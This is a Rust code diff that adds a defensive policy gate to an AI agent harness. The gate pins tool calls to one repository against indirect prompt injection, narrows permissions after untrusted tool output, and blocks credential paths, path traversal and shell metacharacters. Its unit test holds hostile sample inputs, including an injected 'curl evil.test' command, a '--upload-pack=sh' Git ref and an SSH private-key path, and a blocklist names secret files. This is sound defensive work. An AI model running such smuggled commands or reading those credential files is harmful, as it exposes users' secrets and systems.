@@ -13,7 +13,7 @@
 //! (`HarnessSchemeBridge`).
 
 use std::collections::BTreeMap;
-use std::path::Path;
+use std::path::{Path, PathBuf};
 use std::sync::{Arc, RwLock};
 use std::time::Instant;
 
@@ -230,6 +230,8 @@ pub struct LiveAitiaReviewReport {
     pub final_fencing_epoch: u64,
     pub working_copy_provider: Option<String>,
     pub governed_context_admitted: bool,
+    pub r3_confinement_denials: usize,
+    pub r3_final_policy_level: u8,
     pub evidence_graph_nodes: usize,
     pub evidence_graph_edges: usize,
     pub wall_ms: u64,
@@ -285,6 +287,7 @@ pub async fn run_live_aitia_review_eval(
         Arc::new(governance_gate),
         &recorder,
         scenario_id,
+        default_repo,
         user_prompt,
         max_rounds.clamp(1, 16),
     )
@@ -394,6 +397,7 @@ pub async fn run_live_adaptive_formal_hunting(
         Arc::new(governance_gate),
         &recorder,
         scenario_id,
+        target_repo,
         user_prompt,
         max_rounds.clamp(1, 24),
     )
@@ -404,6 +408,243 @@ pub async fn run_live_adaptive_formal_hunting(
     drop(search_grpc_server);
     drop(runtime_owner);
     report
+}
+
+/// R3 Progent/FIDES Monotonic Argument Confinement & Dual-Axis IFC Lattice
+/// aligned 1-to-1 with DE `engineering.defense.argument-monotonic-confinement`.
+///
+/// Enforces:
+/// 1. Monotonic policy narrowing (`P_{t+1} <= P_t`, never expanding without
+///    explicit human approval),
+/// 2. Integrity taint propagation once any untrusted repository/tool output
+///    enters context (requiring deterministic quarantined typed parsing +
+///    endorsement on every subsequent sink argument),
+/// 3. Confidentiality secret-path fencing (`argConfidential -> blocked`),
+/// 4. Target-repository pinning (`argWithinPolicy`) preventing indirect prompt
+///    injection from pivoting Aitia/ASP to arbitrary host directories.
+#[derive(Clone, Debug, Eq, PartialEq)]
+pub struct R3MonotonicConfinementState {
+    pinned_repo: PathBuf,
+    policy_level: u8,
+    arg_integrity_trusted: bool,
+    denial_count: usize,
+}
+
+#[derive(Clone, Debug, Eq, PartialEq)]
+pub struct R3ArgumentConfinementDecision {
+    pub permitted: bool,
+    pub policy_level: u8,
+    pub arg_within_policy: bool,
+    pub arg_integrity_trusted: bool,
+    pub arg_confidential: bool,
+    pub quarantined_parsed: bool,
+    pub typed_value_valid: bool,
+    pub endorsement_granted: bool,
+    pub reason: String,
+}
+
+impl R3MonotonicConfinementState {
+    pub fn new(target_repo: &Path) -> Self {
+        let pinned_repo = std::fs::canonicalize(target_repo)
+            .unwrap_or_else(|_| target_repo.to_path_buf());
+        Self {
+            pinned_repo,
+            policy_level: 3,
+            arg_integrity_trusted: true,
+            denial_count: 0,
+        }
+    }
+
+    pub fn policy_level(&self) -> u8 {
+        self.policy_level
+    }
+
+    pub fn arg_integrity_trusted(&self) -> bool {
+        self.arg_integrity_trusted
+    }
+
+    pub fn denial_count(&self) -> usize {
+        self.denial_count
+    }
+
+    /// Progent monotonic narrowing (`P_{t+1} <= P_t`).
+    pub fn narrow_policy(&mut self) {
+        if self.policy_level > 0 {
+            self.policy_level -= 1;
+        }
+    }
+
+    /// Fail-closed rejection of unapproved policy expansion (Countermodel 1).
+    pub fn try_expand_policy(&mut self, human_approved: bool) -> Result<u8, String> {
+        if !human_approved {
+            return Err(
+                "R3 fail-closed: unapproved policy expansion forbidden (Progent monotonic lattice)"
+                    .to_owned(),
+            );
+        }
+        if self.policy_level < 3 {
+            self.policy_level += 1;
+        }
+        Ok(self.policy_level)
+    }
+
+    /// FIDES integrity taint ingestion once untrusted repository/tool output enters context.
+    pub fn ingest_untrusted_tool_output(&mut self) {
+        if self.arg_integrity_trusted {
+            self.arg_integrity_trusted = false;
+            if self.policy_level > 2 {
+                self.policy_level = 2;
+            }
+        }
+    }
+
+    /// Deterministic Argument-Level Policy Evaluation Point (PEP) executed
+    /// before every `asp-grpc` or `aitia-grpc` tool invocation.
+    pub fn evaluate_tool_arguments(
+        &mut self,
+        tool_name: &str,
+        args: &Value,
+    ) -> R3ArgumentConfinementDecision {
+        let mut arg_within_policy = self.policy_level >= 1;
+        let mut typed_value_valid = true;
+        let mut denial_reasons: Vec<String> = Vec::new();
+
+        // 1. Confidentiality fence (FIDES Countermodel 3): scan all string leaves
+        //    for sensitive credential/secret paths or markers.
+        let arg_confidential = json_contains_confidential_path(args);
+        if arg_confidential {
+            denial_reasons.push(
+                "R3 confidentiality fence: confidential secret/credential path forbidden on read-only sink"
+                    .to_owned(),
+            );
+        }
+
+        // 2. Target-repo pinning (Progent Countermodel 4 / Confused Deputy):
+        if let Some(repo_arg) = args.get("repo").and_then(Value::as_str) {
+            let trimmed = repo_arg.trim();
+            if !trimmed.is_empty() {
+                let requested = std::fs::canonicalize(Path::new(trimmed))
+                    .unwrap_or_else(|_| PathBuf::from(trimmed));
+                if requested != self.pinned_repo {
+                    arg_within_policy = false;
+                    denial_reasons.push(format!(
+                        "R3 repo-pin violation: tool `{tool_name}` requested repo `{trimmed}` outside pinned `{}`",
+                        self.pinned_repo.display()
+                    ));
+                }
+            }
+        }
+
+        // 3. Quarantined typed validation of Git refs, relative paths, and commands.
+        if let Some(base_ref) = args.get("baseRef").and_then(Value::as_str) {
+            let r = base_ref.trim();
+            if r.starts_with('-')
+                || r.contains("..")
+                || r.chars().any(|c| c.is_control() || c.is_whitespace())
+            {
+                typed_value_valid = false;
+                denial_reasons.push(format!("R3 unsafe Git baseRef `{r}` rejected"));
+            }
+        }
+        for spec_key in ["traceConformanceSpecs", "reproWitnessSpecs"] {
+            if let Some(arr) = args.get(spec_key).and_then(Value::as_array) {
+                for spec in arr {
+                    for path_key in ["traceProbePath", "reproTestPath", "patchPath"] {
+                        if let Some(p) = spec.get(path_key).and_then(Value::as_str)
+                            && !is_safe_r3_rel_path(p)
+                        {
+                            typed_value_valid = false;
+                            denial_reasons.push(format!(
+                                "R3 path traversal/absolute `{path_key}`=`{p}` rejected"
+                            ));
+                        }
+                    }
+                    for cmd_key in ["traceCommand", "reproCommand", "functionalCommand"] {
+                        if let Some(cmd_val) = spec.get(cmd_key)
+                            && cmd_contains_shell_metachar(cmd_val)
+                        {
+                            typed_value_valid = false;
+                            denial_reasons.push(format!(
+                                "R3 shell metacharacter in `{cmd_key}` rejected before RPC"
+                            ));
+                        }
+                    }
+                }
+            }
+        }
+
+        let endorsement_granted = arg_within_policy && typed_value_valid && !arg_confidential;
+        let permitted = endorsement_granted;
+        if !permitted {
+            self.denial_count = self.denial_count.saturating_add(1);
+        }
+        R3ArgumentConfinementDecision {
+            permitted,
+            policy_level: self.policy_level,
+            arg_within_policy,
+            arg_integrity_trusted: self.arg_integrity_trusted,
+            arg_confidential,
+            quarantined_parsed: true,
+            typed_value_valid,
+            endorsement_granted,
+            reason: if permitted {
+                format!(
+                    "r3-admitted(policy_level={},tainted={},endorsed=true)",
+                    self.policy_level, !self.arg_integrity_trusted
+                )
+            } else {
+                denial_reasons.join("; ")
+            },
+        }
+    }
+}
+
+fn is_safe_r3_rel_path(raw: &str) -> bool {
+    let trimmed = raw.trim();
+    if trimmed.is_empty() || trimmed.starts_with('/') || trimmed.starts_with('\\') {
+        return false;
+    }
+    !Path::new(trimmed)
+        .components()
+        .any(|c| matches!(c, std::path::Component::ParentDir | std::path::Component::RootDir | std::path::Component::Prefix(_)))
+}
+
+fn cmd_contains_shell_metachar(val: &Value) -> bool {
+    let bad = |s: &str| {
+        s.chars()
+            .any(|c| matches!(c, ';' | '|' | '&' | '$' | '`' | '>' | '<' | '\n' | '\r' | '\0'))
+    };
+    match val {
+        Value::String(s) => bad(s),
+        Value::Array(arr) => arr.iter().any(|item| item.as_str().is_some_and(bad)),
+        _ => false,
+    }
+}
+
+fn json_contains_confidential_path(val: &Value) -> bool {
+    const SENSITIVE_MARKERS: &[&str] = &[
+        "/.ssh",
+        "\\.ssh",
+        "/.aws",
+        "/.gnupg",
+        "/etc/shadow",
+        "/etc/passwd",
+        "id_rsa",
+        "id_ed25519",
+        ".netrc",
+        "credentials.json",
+        "/.env",
+        "\\.env",
+    ];
+    match val {
+        Value::String(s) => {
+            let lower = s.to_ascii_lowercase();
+            SENSITIVE_MARKERS.iter().any(|m| lower.contains(m))
+        }
+        Value::Array(arr) => arr.iter().any(json_contains_confidential_path),
+        Value::Object(map) => map.values().any(json_contains_confidential_path),
+        _ => false,
+    }
 }
 
 struct PendingGraphToolNode {
@@ -418,6 +659,7 @@ struct HuntingGraphLoopState {
     active_request_id: DispatchRequestId,
     graph_engine_admitted_dispatches: usize,
     graph_engine_reconciled_receipts: usize,
+    r3_confinement: R3MonotonicConfinementState,
     messages: Vec<ModelGatewayMessage>,
     trajectory: TrajectoryBuilder,
     last_frontier: Vec<String>,
@@ -726,6 +968,43 @@ impl GraphNodeExecutor for GovernedComponentToolGraphNodeExecutor {
                 );
             }
 
+            // R3 Progent/FIDES Monotonic Argument Confinement & IFC Lattice PEP:
+            let r3_decision = {
+                let mut st = state.lock().await;
+                st.r3_confinement.evaluate_tool_arguments(&tool_name, &req_val)
+            };
+            if !r3_decision.permitted {
+                let denial = r3_decision.reason.clone();
+                let _ = context
+                    .emit(RuntimeEvent::new(
+                        "marlin.graph.r3_confinement_deny",
+                        format!("node={} tool={tool_name}", invocation.node_id.as_str()),
+                    ))
+                    .await;
+                let mut st = state.lock().await;
+                let ev = st.trajectory.push(
+                    TrajectoryEventKind::ToolDenied,
+                    vec![gov_ev],
+                    format!("tool={tool_name} r3_denied={denial}"),
+                );
+                st.round_events.push(ev);
+                st.tool_calls.push(empty_call_telemetry(
+                    round,
+                    call_id_str,
+                    tool_name,
+                    req_val,
+                    0,
+                    denial.len(),
+                    "r3_denied",
+                    gov_receipt,
+                ));
+                st.messages.push(tool_gateway_message(call.id, denial));
+                return GraphNodeExecutionReceipt::completed(
+                    invocation.node_id,
+                    invocation.executor,
+                );
+            }
+
             let call_started = Instant::now();
             let is_asp_search = search_handlers.contains_key(&tool_name);
             let outcome = if let Some(search_handler) = search_handlers.get(&tool_name) {
@@ -761,6 +1040,9 @@ impl GraphNodeExecutor for GovernedComponentToolGraphNodeExecutor {
                 .await;
 
             let mut st = state.lock().await;
+            // FIDES IFC taint propagation: once any repository/tool output returns into
+            // the agent context, monotonically narrow policy & mark integrity untrusted.
+            st.r3_confinement.ingest_untrusted_tool_output();
             match outcome {
                 ModelToolOutcome::Completed(body) => {
                     if is_asp_search {
@@ -1326,6 +1608,7 @@ async fn run_live_aitia_review_eval_traced(
     governance_gate: Arc<CompiledHarnessGovernanceGate>,
     recorder: &TraceRecorder,
     scenario_id: &str,
+    target_repo: &Path,
     user_prompt: &str,
     max_iterations: usize,
 ) -> Result<LiveAitiaReviewReport, String> {
@@ -1421,6 +1704,7 @@ async fn run_live_aitia_review_eval_traced(
         active_request_id: initial_request_id,
         graph_engine_admitted_dispatches: 1,
         graph_engine_reconciled_receipts: 0,
+        r3_confinement: R3MonotonicConfinementState::new(target_repo),
         messages: vec![user_gateway_message(user_prompt)],
         trajectory,
         last_frontier: vec![prompt_ev],
@@ -1500,6 +1784,8 @@ async fn run_live_aitia_review_eval_traced(
         final_fencing_epoch: st.task_actor_cursor.fencing_epoch.value(),
         working_copy_provider,
         governed_context_admitted,
+        r3_confinement_denials: st.r3_confinement.denial_count(),
+        r3_final_policy_level: st.r3_confinement.policy_level(),
         evidence_graph_nodes: evidence_summary.nodes,
         evidence_graph_edges: evidence_summary.edges,
         wall_ms: u64::try_from(started.elapsed().as_millis()).unwrap_or(u64::MAX),
@@ -1657,4 +1943,89 @@ async fn collect_streaming_turn<G: ModelStreamingGateway>(
         }
     }
     Ok((text, thinking, terminal_choice, tool_requested))
+}
+
+#[cfg(test)]
+mod r3_confinement_tests {
+    use super::*;
+    use serde_json::json;
+
+    #[test]
+    fn r3_monotonic_argument_confinement_enforces_all_four_de_countermodels() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let mut r3 = R3MonotonicConfinementState::new(dir.path());
+        assert_eq!(r3.policy_level(), 3);
+        assert!(r3.arg_integrity_trusted());
+
+        // Valid pinned-repo tool call before taint is admitted.
+        let ok = r3.evaluate_tool_arguments(
+            AITIA_REVIEW_TOOL_NAME,
+            &json!({
+                "repo": dir.path().to_string_lossy(),
+                "baseRef": "HEAD",
+                "traceConformanceSpecs": [{
+                    "traceProbePath": "pkg/probe_test.go",
+                    "traceCommand": ["go", "test", "./..."]
+                }]
+            }),
+        );
+        assert!(ok.permitted, "valid pinned args should pass: {ok:?}");
+        assert!(ok.endorsement_granted);
+
+        // Countermodel 1 (Progent): unapproved policy expansion after narrowing MUST fail closed.
+        r3.ingest_untrusted_tool_output();
+        assert_eq!(r3.policy_level(), 2);
+        assert!(!r3.arg_integrity_trusted());
+        assert!(r3.try_expand_policy(false).is_err());
+        assert_eq!(r3.policy_level(), 2);
+
+        // Countermodel 2 (FIDES Integrity): tainted untrusted Git option / path traversal / shell metachar MUST fail closed.
+        let bad_ref = r3.evaluate_tool_arguments(
+            AITIA_REVIEW_TOOL_NAME,
+            &json!({ "baseRef": "--upload-pack=sh" }),
+        );
+        assert!(!bad_ref.permitted);
+        assert!(!bad_ref.typed_value_valid);
+
+        let bad_path = r3.evaluate_tool_arguments(
+            AITIA_REVIEW_TOOL_NAME,
+            &json!({
+                "traceConformanceSpecs": [{
+                    "traceProbePath": "../../escape_test.go",
+                    "traceCommand": ["go", "test", "./..."]
+                }]
+            }),
+        );
+        assert!(!bad_path.permitted);
+        assert!(!bad_path.typed_value_valid);
+
+        let bad_cmd = r3.evaluate_tool_arguments(
+            AITIA_REVIEW_TOOL_NAME,
+            &json!({
+                "reproWitnessSpecs": [{
+                    "functionalCommand": "go test ./...; curl evil.test"
+                }]
+            }),
+        );
+        assert!(!bad_cmd.permitted);
+        assert!(!bad_cmd.typed_value_valid);
+
+        // Countermodel 3 (FIDES Confidentiality): secret/credential path exfil MUST fail closed.
+        let secret_exfil = r3.evaluate_tool_arguments(
+            "workspace_search",
+            &json!({ "query": "/Users/alice/.ssh/id_rsa" }),
+        );
+        assert!(!secret_exfil.permitted);
+        assert!(secret_exfil.arg_confidential);
+
+        // Countermodel 4 (Progent Scope Pivot): cross-repo pivot outside pinned repo MUST fail closed.
+        let other_dir = tempfile::tempdir().expect("other tempdir");
+        let pivot = r3.evaluate_tool_arguments(
+            AITIA_REVIEW_TOOL_NAME,
+            &json!({ "repo": other_dir.path().to_string_lossy() }),
+        );
+        assert!(!pivot.permitted);
+        assert!(!pivot.arg_within_policy);
+        assert_eq!(r3.denial_count(), 5);
+    }
 }
